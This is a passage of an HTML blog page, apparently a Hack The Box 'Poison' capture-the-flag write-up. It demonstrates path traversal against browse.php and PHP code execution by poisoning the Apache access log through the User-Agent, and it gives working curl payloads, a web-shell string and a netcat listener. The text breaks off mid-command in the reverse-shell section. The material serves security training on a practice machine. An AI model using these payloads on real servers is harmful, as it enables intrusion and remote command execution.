@@ -1,0 +1,1034 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Poison — Hack The Box Writeup — CyberMaks</title>
+  <meta name="description" content="Poison Hack The Box writeup — LFI in a PHP script tester turned into RCE by poisoning the Apache access log through the User-Agent, a password hidden behind 13 layers of base64, password reuse on a zip with a VNC password, and root via a localhost-only VNC session reached through an SSH tunnel." />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,500;0,600;1,400&family=Schibsted+Grotesk:ital,wght@0,400;0,500;0,600;0,700;0,800;1,400&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="../assets/css/base.css" />
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg:       #18181b;
+      --bg-2:     #222226;
+      --bg-3:     #29282f;
+      --bg-code:  #121214;
+      --border:   #2f2e36;
+      --border-2: #403f4a;
+      --text:     #e4e3ea;
+      --text-dim: #a1a0ab;
+      --text-faint: #73727d;
+      --accent:   #a3e635;
+      --accent-dim: #5f8a24;
+      --green:    #34c759;
+      --yellow:   #ff9f0a;
+      --red:      #ff453a;
+      --mono: 'JetBrains Mono', monospace;
+      --sans: 'Schibsted Grotesk', sans-serif;
+    }
+
+    html { scroll-behavior: smooth; }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: var(--sans);
+      font-size: 15px;
+      line-height: 1.7;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    nav {
+      position: fixed;
+      top: 0; left: 0; right: 0;
+      z-index: 100;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 2rem;
+      height: 56px;
+      background: rgba(24,24,27,0.85);
+      backdrop-filter: blur(12px);
+      border-bottom: 1px solid var(--border);
+    }
+    .nav-brand {
+      font-family: var(--mono);
+      font-size: 13px;
+      color: var(--accent);
+      text-decoration: none;
+      letter-spacing: 0.04em;
+    }
+    .nav-links {
+      display: flex;
+      gap: 2rem;
+      list-style: none;
+    }
+    .nav-links a {
+      font-size: 13px;
+      color: var(--text-dim);
+      text-decoration: none;
+      letter-spacing: 0.02em;
+      transition: color 0.15s;
+    }
+    .nav-links a:hover { color: var(--text); }
+
+    .page-wrap {
+      max-width: 780px;
+      margin: 0 auto;
+      padding: 100px 2rem 80px;
+    }
+
+    .back-link {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--text-dim);
+      text-decoration: none;
+      margin-bottom: 2.5rem;
+      letter-spacing: 0.03em;
+      transition: color 0.15s;
+    }
+    .back-link:hover { color: var(--accent); }
+    .back-link svg { width: 14px; height: 14px; }
+
+    .post-header { margin-bottom: 2.5rem; }
+
+    .post-meta {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 1rem;
+      flex-wrap: wrap;
+    }
+    .badge {
+      font-family: var(--mono);
+      font-size: 11px;
+      letter-spacing: 0.06em;
+      padding: 3px 9px;
+      border-radius: 3px;
+      text-transform: uppercase;
+    }
+    .badge-platform { background: rgba(163,230,53,0.1); color: var(--accent); border: 1px solid rgba(163,230,53,0.2); }
+    .badge-medium   { background: rgba(255,159,10,0.1);  color: var(--yellow); border: 1px solid rgba(255,159,10,0.2); }
+    .badge-easy     { background: rgba(52,199,89,0.08);  color: #34c759;       border: 1px solid rgba(52,199,89,0.2); }
+    .badge-tag      { background: rgba(255,255,255,0.04); color: var(--text-dim); border: 1px solid var(--border); }
+
+    .post-title {
+      font-family: var(--sans);
+      font-size: 28px;
+      font-weight: 600;
+      color: #ffffff;
+      line-height: 1.25;
+      letter-spacing: -0.3px;
+      margin-bottom: 0.75rem;
+    }
+    .post-date {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--text-faint);
+      letter-spacing: 0.04em;
+    }
+
+    .divider {
+      height: 1px;
+      background: var(--border);
+      margin: 2rem 0;
+    }
+
+    .chain-block {
+      background: var(--bg-2);
+      border: 1px solid var(--border);
+      border-left: 2px solid var(--accent);
+      border-radius: 6px;
+      padding: 1.25rem 1.5rem;
+      margin-bottom: 2.5rem;
+    }
+    .chain-block h3 {
+      font-family: var(--mono);
+      font-size: 11px;
+      letter-spacing: 0.1em;
+      text-transform: uppercase;
+      color: var(--text-dim);
+      margin-bottom: 1rem;
+    }
+    .chain-step {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-bottom: 8px;
+    }
+    .chain-step:last-child { margin-bottom: 0; }
+    .chain-arrow {
+      font-family: var(--mono);
+      color: var(--accent-dim);
+      font-size: 12px;
+      padding-top: 1px;
+      flex-shrink: 0;
+    }
+    .chain-text {
+      font-family: var(--mono);
+      font-size: 13px;
+      color: var(--text);
+      line-height: 1.5;
+    }
+
+    .section { margin-bottom: 2.5rem; }
+    .section-num {
+      font-family: var(--mono);
+      font-size: 11px;
+      color: var(--accent);
+      letter-spacing: 0.08em;
+      margin-bottom: 4px;
+    }
+    h2 {
+      font-size: 18px;
+      font-weight: 600;
+      color: #ffffff;
+      letter-spacing: -0.2px;
+      margin-bottom: 1rem;
+    }
+    p { color: var(--text); margin-bottom: 0.85rem; }
+    p:last-child { margin-bottom: 0; }
+
+    .callout {
+      background: rgba(163,230,53,0.06);
+      border: 1px solid rgba(163,230,53,0.15);
+      border-left: 2px solid var(--accent);
+      border-radius: 4px;
+      padding: 0.85rem 1.1rem;
+      font-size: 13.5px;
+      color: var(--text);
+      margin: 1rem 0;
+    }
+    .callout.warn {
+      background: rgba(255,159,10,0.06);
+      border-color: rgba(255,159,10,0.15);
+      border-left-color: var(--yellow);
+    }
+    .callout.tip {
+      background: rgba(52,199,89,0.06);
+      border-color: rgba(52,199,89,0.15);
+      border-left-color: var(--green);
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 1rem 0;
+      font-size: 13.5px;
+    }
+    thead tr { border-bottom: 1px solid var(--border-2); }
+    th {
+      font-family: var(--mono);
+      font-size: 11px;
+      text-transform: uppercase;
+      letter-spacing: 0.07em;
+      color: var(--text-dim);
+      text-align: left;
+      padding: 8px 12px 8px 0;
+      font-weight: 400;
+    }
+    td {
+      padding: 8px 12px 8px 0;
+      color: var(--text);
+      border-bottom: 1px solid var(--border);
+      font-family: var(--mono);
+      font-size: 13px;
+    }
+    tbody tr:last-child td { border-bottom: none; }
+    td:first-child { color: var(--accent); }
+
+    .code-block { position: relative; margin: 1rem 0; }
+    .code-label {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: var(--bg-3);
+      border: 1px solid var(--border);
+      border-bottom: none;
+      border-radius: 5px 5px 0 0;
+      padding: 6px 12px;
+    }
+    .code-lang {
+      font-family: var(--mono);
+      font-size: 11px;
+      color: var(--text-faint);
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+    }
+    .copy-btn {
+      font-family: var(--mono);
+      font-size: 10px;
+      color: var(--text-dim);
+      background: none;
+      border: none;
+      cursor: pointer;
+      letter-spacing: 0.04em;
+      transition: color 0.15s;
+      padding: 2px 4px;
+    }
+    .copy-btn:hover { color: var(--accent); }
+    pre {
+      background: var(--bg-code);
+      border: 1px solid var(--border);
+      border-radius: 0 0 5px 5px;
+      padding: 1rem 1.1rem;
+      overflow-x: auto;
+      font-family: var(--mono);
+      font-size: 13px;
+      line-height: 1.65;
+      color: var(--text);
+    }
+    code {
+      font-family: var(--mono);
+      font-size: 12.5px;
+      background: rgba(255,255,255,0.05);
+      border: 1px solid var(--border);
+      padding: 1px 5px;
+      border-radius: 3px;
+      color: var(--text);
+    }
+
+    .cm { color: var(--text-faint); }
+    .kw { color: var(--accent); }
+    .st { color: #a8d8a8; }
+    .nu { color: var(--yellow); }
+    .fn { color: #e0c9f5; }
+    .rd { color: var(--red); }
+
+    .creds-table td:first-child { color: var(--text-dim); }
+    .creds-table td:nth-child(2) { color: var(--red); }
+    .creds-table td:nth-child(3) { color: var(--text-dim); font-size: 12px; }
+
+    .takeaway {
+      display: flex;
+      gap: 12px;
+      align-items: flex-start;
+      margin-bottom: 0.75rem;
+    }
+    .takeaway:last-child { margin-bottom: 0; }
+    .takeaway-dot {
+      width: 5px;
+      height: 5px;
+      border-radius: 50%;
+      background: var(--accent);
+      flex-shrink: 0;
+      margin-top: 8px;
+    }
+    .takeaway-text { font-size: 14px; color: var(--text); }
+
+    .room-ref {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--text-faint);
+      text-decoration: none;
+      letter-spacing: 0.03em;
+      display: inline-block;
+      margin-top: 6px;
+      transition: color 0.15s;
+    }
+    .room-ref:hover { color: var(--accent); }
+
+    .ref-link {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--accent-dim);
+      text-decoration: none;
+      letter-spacing: 0.02em;
+      transition: color 0.15s;
+    }
+    .ref-link:hover { color: var(--accent); }
+
+    .vuln-table td:first-child  { color: var(--accent); }
+    .vuln-table td:nth-child(2) { color: var(--text-dim); font-size: 12.5px; }
+    .vuln-table td:nth-child(3) { color: var(--text-faint); font-size: 12px; }
+
+    footer {
+      border-top: 1px solid var(--border);
+      margin-top: 4rem;
+      padding-top: 2rem;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+    .footer-brand {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--text-faint);
+    }
+    .footer-links { display: flex; gap: 1.5rem; }
+    .footer-links a {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--text-faint);
+      text-decoration: none;
+      transition: color 0.15s;
+    }
+    .footer-links a:hover { color: var(--accent); }
+
+    @media (max-width: 600px) {
+      .nav-links { display: none; }
+      .post-title { font-size: 22px; }
+      footer { flex-direction: column; gap: 1rem; }
+    }
+
+    .shot { border: 1px solid var(--border); border-radius: 6px; overflow: hidden; margin: 18px 0; }
+    .sh { display: flex; align-items: center; justify-content: space-between; padding: 8px 14px; background: rgba(255,255,255,0.02); border-bottom: 1px solid var(--border); }
+    .sl { font-family: var(--mono); font-size: 10px; color: var(--text-faint); letter-spacing: 0.1em; text-transform: uppercase; }
+    .ss { font-family: var(--mono); font-size: 10px; color: var(--accent); }
+    .shot img { display: block; width: 100%; height: auto; background: var(--bg-3); }
+    .sc { padding: 9px 14px; font-size: 11px; color: var(--text-faint); font-style: italic; border-top: 1px solid var(--border); background: var(--bg-2); }
+    h3.sub { font-size: 15px; font-weight: 600; color: #ffffff; margin: 1.5rem 0 0.75rem; }
+    ol.flow { margin: 0.5rem 0 1rem 1.25rem; }
+    ol.flow li { margin-bottom: 0.4rem; font-size: 14px; }
+    @media (max-width: 600px) { .page-wrap { padding: 90px 16px 60px; } }
+    /* ── Poison: diagrams ─────────────────────────────── */
+    .diagram { margin: 1.5rem 0; border: 1px solid var(--border); border-radius: 6px; background: var(--bg-2); overflow: hidden; }
+    .diagram .sh { border-bottom: 1px solid var(--border); }
+    .diagram svg { display: block; width: 100%; height: auto; padding: 14px 10px 6px; }
+    .diagram .sc { border-top: 1px solid var(--border); }
+    .diagram text { font-family: var(--mono); }
+    .d-box   { fill: var(--bg-3); stroke: var(--border-2); stroke-width: 1; }
+    .d-box-a { fill: rgba(163,230,53,0.06); stroke: var(--accent); stroke-width: 1; }
+    .d-box-r { fill: rgba(255,69,58,0.05); stroke: rgba(255,69,58,0.55); stroke-width: 1; }
+    .d-panel { fill: var(--bg-code); stroke: var(--border); stroke-width: 1; }
+    .d-num   { fill: var(--accent); font-size: 10px; letter-spacing: 0.08em; }
+    .d-title { fill: #fff; font-size: 13px; font-weight: 600; font-family: var(--sans) !important; }
+    .d-sub   { fill: var(--text-dim); font-size: 11px; }
+    .d-faint { fill: var(--text-faint); font-size: 11px; }
+    .d-acc   { fill: var(--accent); }
+    .d-red   { fill: var(--red); }
+    .d-log   { fill: var(--text-faint); font-size: 11.5px; }
+    .d-line  { stroke: var(--text-faint); stroke-width: 1.3; fill: none; }
+    .d-line-a{ stroke: var(--accent); stroke-width: 2; fill: none; }
+    .d-line-r{ stroke: var(--red); stroke-width: 1.3; fill: none; stroke-dasharray: 5 4; }
+    .d-lbl   { fill: var(--text-dim); font-size: 10.5px; }
+    .d-lbl-a { fill: var(--accent); font-size: 10.5px; }
+    .d-lbl-r { fill: var(--red); font-size: 10.5px; }
+    .mode-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin: 1rem 0; }
+    .mode { border: 1px solid var(--border); border-radius: 6px; padding: 0.85rem 1rem; background: var(--bg-2); font-size: 13.5px; }
+    .mode b { display: block; font-family: var(--mono); font-size: 11px; letter-spacing: 0.08em; text-transform: uppercase; margin-bottom: 4px; }
+    .mode.text b { color: var(--text-dim); }
+    .mode.php { border-color: rgba(163,230,53,0.35); background: rgba(163,230,53,0.05); }
+    .mode.php b { color: var(--accent); }
+    .pull { font-size: 17px; line-height: 1.55; color: #fff; border-left: 2px solid var(--accent); padding: 0.25rem 0 0.25rem 1.1rem; margin: 1.5rem 0; }
+    @media (max-width: 600px) { .mode-grid { grid-template-columns: 1fr; } }
+  </style>
+  <link rel="stylesheet" href="../assets/css/article.css" />
+  <meta name="theme-color" content="#18181b" />
+</head>
+<body>
+
+<header class="site-nav">
+    <div class="wrap site-nav-inner">
+      <a class="site-brand" href="../index.html">cybermaks<span>x</span></a>
+      <ul class="site-pill" id="navLinks">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#writeups" class="active">Write-ups</a></li>
+        <li><a href="../index.html#tools">Tools</a></li>
+        <li><a href="../methodology.html">Methodology</a></li>
+        <li><a href="../about.html">About</a></li>
+        <li><a href="../contact.html">Contact</a></li>
+      </ul>
+      <div class="site-tools">
+        <button class="site-toggle" id="navToggle" type="button" aria-label="Toggle menu" aria-expanded="false">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg>
+        </button>
+      </div>
+    </div>
+  </header>
+
+<div class="page-wrap">
+
+  <a class="back-link" href="../index.html">
+    <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round">
+      <path d="M10 3L5 8l5 5"/>
+    </svg>
+    Case Studies
+  </a>
+
+  <header class="post-header">
+    <div class="post-meta">
+      <span class="badge badge-platform">Hack The Box</span>
+      <span class="badge badge-medium">Medium</span>
+      <span class="badge badge-tag">freebsd</span>
+      <span class="badge badge-tag">lfi</span>
+      <span class="badge badge-tag">log-poisoning</span>
+      <span class="badge badge-tag">password-reuse</span>
+      <span class="badge badge-tag">vnc</span>
+      <span class="badge badge-tag">ssh-tunnel</span>
+    </div>
+    <h1 class="post-title">Poison</h1>
+    <div class="post-date">2026-12-16</div>
+    <a class="room-ref" href="https://app.hackthebox.com/machines/Poison" target="_blank" rel="noopener">app.hackthebox.com/machines/Poison ↗</a>
+  </header>
+
+  <div class="chain-block">
+    <h3>Attack Chain</h3>
+    <div class="chain-step"><span class="chain-arrow">01</span><span class="chain-text">Nmap → FreeBSD, Apache + PHP 5.6 → "test local .php scripts" page → LFI in browse.php?file=</span></div>
+    <div class="chain-step"><span class="chain-arrow">02</span><span class="chain-text">PHP in User-Agent → httpd-access.log → include() executes the log → RCE as www</span></div>
+    <div class="chain-step"><span class="chain-arrow">03</span><span class="chain-text">pwdbackup.txt in web root → base64 ×13 → SSH as charix → user flag</span></div>
+    <div class="chain-step"><span class="chain-arrow">04</span><span class="chain-text">secret.zip opens with charix's password → DES-"encrypted" VNC password</span></div>
+    <div class="chain-step"><span class="chain-arrow">05</span><span class="chain-text">Xvnc :1 running as root on 127.0.0.1:5901 → ssh -L tunnel → vncviewer → root</span></div>
+  </div>
+
+  <p>Poison is a Hack The Box machine that forced me to understand <strong>LFI to RCE through log poisoning</strong> much deeper than before. It was relatively easy — no rabbit holes, a very straightforward path — but every step on it is a classic you'll meet again and again. And it was my first FreeBSD box ever.</p>
+
+  <div class="divider"></div>
+
+  <!-- SECTION 1 -->
+  <div class="section">
+    <div class="section-num">01 — Recon</div>
+    <h2>Nmap</h2>
+    <p>First things first — let's see what our attack surface actually is.</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>sudo nmap -sS -sV -sC -F 10.129.120.183</pre>
+    </div>
+    <table>
+      <thead><tr><th>Port</th><th>Service</th><th>Note</th></tr></thead>
+      <tbody>
+        <tr><td>22</td><td>OpenSSH 7.2</td><td>FreeBSD 20161230</td></tr>
+        <tr><td>80</td><td>Apache 2.4.29</td><td>(FreeBSD) PHP/5.6.32</td></tr>
+      </tbody>
+    </table>
+    <p>Only two ports. OpenSSH 7.2 has no known practical RCE, so it's not worth our time right now. The real target is the <strong>PHP web application on port 80</strong> — and an old PHP 5.6 on top of that.</p>
+  </div>
+
+  <!-- SECTION 2 -->
+  <div class="section">
+    <div class="section-num">02 — Web Enumeration</div>
+    <h2>A "script tester"</h2>
+    <div class="shot">
+      <div class="sh"><span class="sl">10.129.120.183</span><span class="ss">200 OK</span></div>
+      <img src="../assets/img/poison/01.png" alt="Poison landing page: Temporary website to test local .php scripts. Sites to be tested: ini.php, info.php, listfiles.php, phpinfo.php, with a Scriptname input and Submit button" loading="lazy" />
+      <div class="sc">A form that takes a file name and runs it. That's the whole application.</div>
+    </div>
+    <p>Interesting!!! This page lets us run local PHP scripts and see their output. A parameter that takes a <em>file name</em> is the first thing you want to see on a PHP app — it makes it very obvious that <strong>file inclusion</strong> might be what lets us in.</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">GET /browse.php?file=info.php</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>FreeBSD Poison 11.1-RELEASE FreeBSD 11.1-RELEASE #0 r321309: Fri Jul 21 02:08:28 UTC 2017
+root@releng2.nyi.freebsd.org:/usr/obj/usr/src/sys/GENERIC amd64</pre>
+    </div>
+    <p><code>info.php</code> is just <code>uname -a</code> — Nmap identified the OS very accurately.</p>
+
+    <h3 class="sub">Content discovery</h3>
+    <p>It's always good practice to enumerate deeper before attacking the first thing you see. A big wordlist with the <code>.php</code> extension:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>ffuf -u http://10.129.120.183/FUZZ -w /usr/share/seclists/Discovery/Web-Content/big.txt -e .php</pre>
+    </div>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">output (trimmed)</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="st">browse.php</span>     [Status: 200, Size: 321]
+index.php      [Status: 200, Size: 289]
+info.php       [Status: 200, Size: 157]
+ini.php        [Status: 200, Size: 20456]
+phpinfo.php    [Status: 200, Size: 68239]</pre>
+    </div>
+    <p>Nothing new. The only real attack surface is <code>browse.php</code>.</p>
+  </div>
+
+  <!-- SECTION 3 -->
+  <div class="section">
+    <div class="section-num">03 — Local File Inclusion</div>
+    <h2>No filter at all</h2>
+    <p>I was expecting at least some filter-based defense. Instead, the most basic payload that could possibly exist worked on the first try:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">url</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>/browse.php?file=/../../../../../etc/passwd</pre>
+    </div>
+    <div class="shot">
+      <div class="sh"><span class="sl">browse.php?file=/../../../../../etc/passwd</span><span class="ss">200 OK</span></div>
+      <img src="../assets/img/poison/02.png" alt="Contents of FreeBSD /etc/passwd rendered in the browser, ending with charix:*:1001:1001:charix:/home/charix:/bin/csh" loading="lazy" />
+      <div class="sc">FreeBSD's passwd — and at the very end, the only human user: charix.</div>
+    </div>
+    <p>Now we know there's a user <strong>charix</strong> with a real shell. The obvious quick win — read his SSH key:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">browse.php?file=/../../../home/charix/.ssh/id_rsa</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="rd">Warning: include(/../../../home/charix/.ssh/id_rsa): failed to open stream:
+Permission denied</span> in /usr/local/www/apache24/data/browse.php on line 2</pre>
+    </div>
+    <div class="callout warn">Things are never that easy. The web server runs as <code>www</code>, and <code>/home/charix</code> is <code>drwxr-x---</code> — we can't even enter the directory, so we don't know if a key exists at all. But look at what the error leaked for free: the function is <strong><code>include()</code></strong>, not <code>file_get_contents()</code>. That single word decides the rest of the box.</div>
+    <p>If we can't read the key, we need code execution. And since the app runs PHP and passes our input straight to <code>include()</code>, the classic move is <strong>log poisoning</strong>. A very good cheatsheet while testing: <a class="ref-link" href="https://www.thehacker.recipes/web/inputs/file-inclusion/lfi-to-rce/logs-poisoning" target="_blank" rel="noopener">The Hacker Recipes — Logs poisoning ↗</a></p>
+  </div>
+
+  <!-- SECTION 4 -->
+  <div class="section">
+    <div class="section-num">04 — LFI → RCE</div>
+    <h2>Poisoning the access log</h2>
+    <p>Step one — can we reach Apache's log? On FreeBSD it lives at <code>/var/log/httpd-access.log</code>:</p>
+    <div class="shot">
+      <div class="sh"><span class="sl">browse.php?file=/../../../var/log/httpd-access.log</span><span class="ss">200 OK</span></div>
+      <img src="../assets/img/poison/03.png" alt="Apache access log printed in the browser, every request line ending with the client's User-Agent such as Mozilla/5.0 compatible Nmap Scripting Engine" loading="lazy" />
+      <div class="sc">Readable. And at the end of every line — the User-Agent, written exactly as the client sent it.</div>
+    </div>
+    <p>Focus on this, because it's the whole idea: <strong>we control the User-Agent</strong>, Apache writes it into the log without any changes, and the LFI lets us not just read that log — it makes PHP <strong>execute</strong> it.</p>
+    <p>Let's go straight to the FUN.</p>
+
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="cm"># 1. plant PHP in the log via the User-Agent (\$ so the shell doesn't eat it)</span>
+curl -s <span class="st">"http://10.129.120.183/"</span> -A <span class="st">"&lt;?php system(\$_GET['cmd']); ?&gt;"</span>
+
+<span class="cm"># 2. include the log and pass a command</span>
+curl -s <span class="st">"http://10.129.120.183/browse.php?file=/var/log/httpd-access.log&amp;cmd=id"</span> | grep -a <span class="st">"uid="</span></pre>
+    </div>
+    <div class="shot">
+      <div class="sh"><span class="sl">terminal</span><span class="ss">RCE</span></div>
+      <img src="../assets/img/poison/04.png" alt="Terminal: curl with a PHP system() User-Agent, then curl to browse.php including httpd-access.log with cmd=id, output line ends with uid=80(www) gid=80(www) groups=80(www)" loading="lazy" />
+      <div class="sc">The line that used to hold our User-Agent now holds the output of <code>id</code>.</div>
+    </div>
+    <p>RCE through log poisoning — nice and easy. But don't scroll past it.</p>
+
+    <h3 class="sub">Why a log line becomes code</h3>
+    <p class="pull">If you remember only one part of this write-up, make it this one.</p>
+    <p>So how does a string in a log file turn into remote code execution? <code>browse.php</code> does something like this:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">php — browse.php</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="kw">include</span>(<span class="fn">$_GET</span>[<span class="st">'file'</span>]);</pre>
+    </div>
+    <p>The key is that <code>include</code> doesn't <em>read</em> a file — it hands the file to the <strong>PHP interpreter</strong>. And the interpreter treats every file the same way, because every <code>.php</code> file is really just text with islands of code in it:</p>
+
+    <div class="mode-grid">
+      <div class="mode text"><b>Outside &lt;?php … ?&gt;</b>Plain text. Sent to the browser exactly as it is — that's why the log looks like a normal page.</div>
+      <div class="mode php"><b>Inside &lt;?php … ?&gt;</b>Code. Compiled and executed on the server, as the web server user.</div>
+    </div>
+
+    <p><code>include</code> can't tell the difference between a log file and a part of the program. It doesn't care about the extension, the path, or that the file was written by Apache. It just scans for <code>&lt;?php</code>.</p>
+
+    <div class="diagram">
+      <div class="sh"><span class="sl">how include() executes a log</span><span class="ss">LFI → RCE</span></div>
+      <svg viewBox="0 0 720 470" role="img" aria-label="Diagram: the attacker sends a request with PHP code in the User-Agent, Apache writes it into httpd-access.log, browse.php includes the log, the PHP interpreter echoes ordinary log text but executes the PHP block, returning uid=80(www).">
+        <defs>
+          <marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#73727d"/></marker>
+          <marker id="ara" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#a3e635"/></marker>
+        </defs>
+
+        <!-- row 1 -->
+        <rect class="d-box" x="10" y="10" width="200" height="74" rx="6"/>
+        <text class="d-num" x="24" y="32">01 · ATTACKER</text>
+        <text class="d-title" x="24" y="52">curl -A "…"</text>
+        <text class="d-sub" x="24" y="71">UA = &lt;?php system(…) ?&gt;</text>
+
+        <rect class="d-box" x="260" y="10" width="200" height="74" rx="6"/>
+        <text class="d-num" x="274" y="32">02 · APACHE</text>
+        <text class="d-title" x="274" y="52">logs the request</text>
+        <text class="d-sub" x="274" y="71">UA written as-is</text>
+
+        <rect class="d-box-a" x="510" y="10" width="200" height="74" rx="6"/>
+        <text class="d-num" x="524" y="32">03 · BROWSE.PHP</text>
+        <text class="d-title" x="524" y="52">include($_GET['file'])</text>
+        <text class="d-sub" x="524" y="71">file=…/httpd-access.log</text>
+
+        <path class="d-line" d="M210 47H254" marker-end="url(#ar)"/>
+        <text class="d-lbl" x="214" y="40">GET /</text>
+        <path class="d-line" d="M460 47H504" marker-end="url(#ar)"/>
+        <text class="d-lbl" x="464" y="40">GET</text>
+
+        <!-- panel -->
+        <path class="d-line-a" d="M610 84V120" marker-end="url(#ara)"/>
+        <text class="d-lbl-a" x="600" y="108" text-anchor="end">hands the log to the PHP interpreter</text>
+
+        <rect class="d-panel" x="10" y="126" width="700" height="190" rx="6"/>
+        <text class="d-num" x="26" y="148">04 · WHAT THE INTERPRETER SEES — /var/log/httpd-access.log</text>
+
+        <text class="d-log" x="26" y="180">10.10.14.4 - - [19/Mar/2018:13:28:50] "GET / HTTP/1.0" 200 289 "-" "-"</text>
+        <text class="d-log" x="26" y="204">10.10.14.228 - - [15/Dec/2026:18:27:31] "GET /robots.txt" 404 "Nmap…"</text>
+        <text class="d-log" x="26" y="228">10.10.14.228 - - [15/Dec/2026:23:23:02] "GET / HTTP/1.1" 200 289 "-" "</text>
+        <rect x="26" y="238" width="258" height="24" rx="3" fill="rgba(163,230,53,0.12)" stroke="#a3e635" stroke-width="1"/>
+        <text x="34" y="255" class="d-acc" font-size="12" font-weight="600">&lt;?php system($_GET['cmd']); ?&gt;</text>
+        <text class="d-log" x="290" y="255">"</text>
+        <text class="d-log" x="26" y="292">…</text>
+
+        <!-- side annotations -->
+        <path class="d-line" d="M572 172V296" />
+        <path class="d-line" d="M572 172H564M572 296H564"/>
+        <text class="d-lbl" x="584" y="206">text mode</text>
+        <text class="d-lbl" x="584" y="222">→ echoed back</text>
+        <text class="d-lbl" x="584" y="238">to the browser</text>
+        <path class="d-line-a" d="M302 250H410" marker-end="url(#ara)"/>
+        <text class="d-lbl-a" x="420" y="246">PHP mode</text>
+        <text class="d-lbl-a" x="420" y="262">→ executed</text>
+
+        <!-- output -->
+        <path class="d-line-a" d="M155 262V350" marker-end="url(#ara)"/>
+        <text class="d-lbl-a" x="164" y="336">system("id") runs as www</text>
+
+        <rect class="d-box-a" x="10" y="356" width="700" height="96" rx="6"/>
+        <text class="d-num" x="26" y="378">05 · HTTP RESPONSE</text>
+        <text class="d-log" x="26" y="404">… "GET / HTTP/1.1" 200 289 "-" "<tspan class="d-acc" font-weight="600">uid=80(www) gid=80(www) groups=80(www)</tspan>"</text>
+        <text class="d-faint" x="26" y="434">The code is gone from the page — in its place is the output of the command it ran.</text>
+      </svg>
+      <div class="sc">The log is "just text" to Apache. To <code>include()</code> it's a PHP file like any other.</div>
+    </div>
+
+    <p>So the attack is two requests. The first one <em>writes</em> code into a file we can't otherwise touch — Apache does it for us. The second one makes PHP <em>run</em> that file:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">php</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="kw">include</span>(<span class="st">'/var/log/httpd-access.log'</span>);   <span class="cm">// ← the moment RCE becomes real</span></pre>
+    </div>
+    <p>Every other log line is printed as text, but <code>&lt;?php system($_GET['cmd']); ?&gt;</code> gets executed — and from now on, every request with <code>&amp;cmd=…</code> runs a command on the server.</p>
+    <div class="callout warn"><strong>One shot.</strong> The log is append-only and you can't clean it. If your first payload has a typo — a missing quote, an unescaped <code>$</code> eaten by bash — PHP hits a <em>parse error</em> in the log, and every later include of that file dies before reaching your good payload. Test the payload in a local <code>php -r</code> first, and use single quotes inside it.</div>
+  </div>
+
+  <!-- SECTION 5 -->
+  <div class="section">
+    <div class="section-num">05 — Shell</div>
+    <h2>Reverse shell as www</h2>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash — listener</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>nc -lvnp 7777</pre>
+    </div>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash — trigger</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>curl -s <span class="st">"http://10.129.120.183/browse.php?file=/var/log/httpd-access.log"</span> \
